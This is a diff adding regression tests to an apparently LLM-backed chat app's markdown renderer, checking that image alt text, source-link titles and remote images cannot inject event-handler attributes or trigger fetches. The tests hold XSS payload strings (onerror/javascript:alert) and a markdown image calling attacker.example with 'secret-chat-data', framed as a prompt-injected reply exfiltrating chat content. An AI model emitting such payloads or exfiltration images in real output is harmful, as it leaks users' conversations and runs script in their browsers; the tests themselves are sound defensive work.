@@ -72,6 +72,73 @@ def test_protocol_relative_links_are_not_rendered_as_relative_links():
 
 def test_image_url_cannot_break_out_into_script():
     """An image URL with a quote must never end up inside an inline JS handler."""
-    (html,) = render("![x](https://a.example/');alert(1)//)")
+    (html,) = render("![x](/media/');alert(1)//)")
     assert "onclick" not in html
     assert "<img " in html
+
+
+# --- 2026-12-16 audit: link pass rescanned the generated <img alt="..."> ---------------------
+
+from html.parser import HTMLParser  # noqa: E402
+
+
+def _event_handler_attrs(html):
+    """Every (tag, attr) pair whose attribute name is an inline event handler (on*)."""
+    found = []
+
+    class _P(HTMLParser):
+        def handle_starttag(self, tag, attrs):
+            found.extend((tag, name) for name, _ in attrs if name.lower().startswith("on"))
+
+        handle_startendtag = handle_starttag
+
+    _P().feed(html)
+    return found
+
+
+def test_link_inside_image_alt_cannot_inject_img_attributes():
+    payload = (
+        "![[a](http://127.0.0.1:1/x) "
+        "[x](https://e.com/x/onerror=location='javascript:alert%281%29'//)"
+    )
+    (html,) = render(payload)
+    assert _event_handler_attrs(html) == []
+    # Only the copy button of code blocks may carry onclick; there is none here.
+    assert "onerror" not in html.split("<img", 1)[-1].split(">", 1)[0]
+
+
+def test_web_page_title_in_source_link_cannot_inject_attributes():
+    """gemini.js appends `**Källa:** [<page title>](<url>)`; the title is attacker-controlled."""
+    title = "Home] ![[a](http://127.0.0.1:1/x) [x](https://e.com/x/onerror=alert(1)//)"
+    (html,) = render(f"Svar.\n\n**Källa:** [{title}](https://example.com/page)")
+    assert _event_handler_attrs(html) == []
+
+
+def test_images_and_links_still_render():
+    (html,) = render("![selfie](/media/selfies/a.jpg) and [site](https://example.com)")
+    assert '<img src="/media/selfies/a.jpg" alt="selfie"' in html
+    assert '<a href="https://example.com" target="_blank"' in html
+    assert "\u0000" not in html
+
+
+def test_inline_code_in_alt_is_dropped_not_restored_into_attribute():
+    (html,) = render("![`x\"y`](/media/selfies/i.png)")
+    img = html.split("<img", 1)[1].split(">", 1)[0]
+    assert "<code>" not in img
+    assert "\u0000" not in html
+
+
+# --- #142: remote images are never fetched automatically -------------------------------------
+
+def test_remote_image_becomes_a_link_not_an_img():
+    """A prompt-injected reply must not make the browser fetch an attacker URL on render."""
+    (html,) = render("![x](https://attacker.example/p?d=secret-chat-data)")
+    assert "<img" not in html
+    assert '<a href="https://attacker.example/p?d=secret-chat-data"' in html
+    assert _event_handler_attrs(html) == []
+
+
+def test_remote_image_with_link_syntax_in_alt_stays_inert():
+    (html,) = render("![[a](https://e.com/x) b](https://attacker.example/i.png)")
+    assert "<img" not in html
+    assert _event_handler_attrs(html) == []
